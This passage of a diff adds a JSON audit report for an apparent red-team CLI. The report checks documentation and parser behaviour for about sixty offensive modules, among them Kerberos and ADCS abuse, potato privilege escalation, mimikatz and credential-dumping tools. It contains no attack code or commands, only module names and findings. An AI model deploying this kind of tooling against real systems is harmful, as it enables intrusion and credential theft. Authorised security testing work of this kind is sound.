+      "error": ""
+    },
+    {
+      "module": "ad-profile",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ad-trusts",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ad-object",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ad-rbcd",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ad-shadow",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ad-badsuccessor",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "kerberos-s4u",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "kerberos-asrep",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "smb-tasklist",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "mssql-query",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "adcs-request",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "adcs-auth",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "adcs-template",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "canary",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "canary",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sliver",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sliver",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "lab-setup",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "command",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "command",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "rubeus",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "rubeus",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharphound",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharphound",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "certify",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "certify",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "seatbelt",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "seatbelt",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpdpapi",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpdpapi",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpup",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpup",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpchrome",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpchrome",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "winpeas",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "winpeas",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "whisker",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "whisker",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "krbrelayup",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "krbrelayup",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ligolo-agent",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "ligolo-agent",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "chisel",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "chisel",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "mimikatz",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "mimikatz",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "lazagne",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "lazagne",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "runascs",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "runascs",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "snaffler",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "snaffler",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sqlrecon",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sqlrecon",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpgpoabuse",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sharpgpoabuse",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "adsearch",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "adsearch",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sigmapotato",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sigmapotato",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "printnotifypotato",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "printnotifypotato",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "godpotato",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "godpotato",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "printspoofer",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "printspoofer",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "juicypotatong",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "juicypotatong",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sweetpotato",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "sweetpotato",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "badpotato",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "badpotato",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "efspotato",
+      "action": "generate",
+      "parser_valid": true,
+      "error": ""
+    },
+    {
+      "module": "efspotato",
+      "action": "execute",
+      "parser_valid": true,
+      "error": ""
+    }
+  ],
+  "issues": [
+    "inventory: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-shares: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-sessions: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-spider: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-dir: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-get: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-script-canary: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; omits the required execute action token",
+    "smb-callback-lnk: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-put: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-delete: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "rdp-shell: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "rdp-exec: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "ldap-users: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "ldap-module: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "bloodhound-collect: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "ad-writable: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "ad-profile: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "ad-trusts: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "ad-object: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; catalog advertises mode read|set|delete but execution also supports children; conditional keys are not represented accurately",
+    "ad-rbcd: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "ad-shadow: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; catalog only shows add form; remove is also valid and does not require out",
+    "ad-badsuccessor: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; catalog only shows add form; remove is also valid and only requires dmsa",
+    "kerberos-s4u: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; catalog omits the dmsa=true variant where spn is not required",
+    "kerberos-asrep: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "smb-tasklist: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "mssql-query: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; catalog marks query as required, but execution defaults to SELECT @@VERSION",
+    "adcs-request: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "adcs-auth: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "adcs-template: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "canary: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "sliver: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "lab-setup: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "command: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "rubeus: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "sharphound: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "certify: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "seatbelt: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "sharpdpapi: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "sharpup: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "sharpchrome: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "winpeas: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "whisker: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "krbrelayup: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "ligolo-agent: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "chisel: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "mimikatz: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "lazagne: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "runascs: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "snaffler: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "sqlrecon: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "sharpgpoabuse: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys; execute path requires --confirm-sensitive but the catalog usage does not show it",
+    "adsearch: contains placeholders, choice syntax, or optional brackets; not a literal one-line command; generic tool sample hides the module variable schema and required keys",
+    "sigmapotato: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "printnotifypotato: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "godpotato: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "printspoofer: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "juicypotatong: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "sweetpotato: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "badpotato: contains placeholders, choice syntax, or optional brackets; not a literal one-line command",
+    "efspotato: contains placeholders, choice syntax, or optional brackets; not a literal one-line command"
+  ],
+  "methodology": [
+    "Imported the live 60-entry MODULES catalog.",
+    "Imported all ToolModuleSpec schemas and rendered required/optional keys from VariableSpec.required/default.",
+    "Audited KillshotCLI.run and each built-in execution handler for accepted actions, conditional requirements, sensitive confirmations, and protocol routing.",
+    "Parsed every primary exact command with killshot_cli.parse_args; all passed.",
+    "Used documentation-only TEST-NET addresses and synthetic credentials; no real secrets."
+  ]
+}
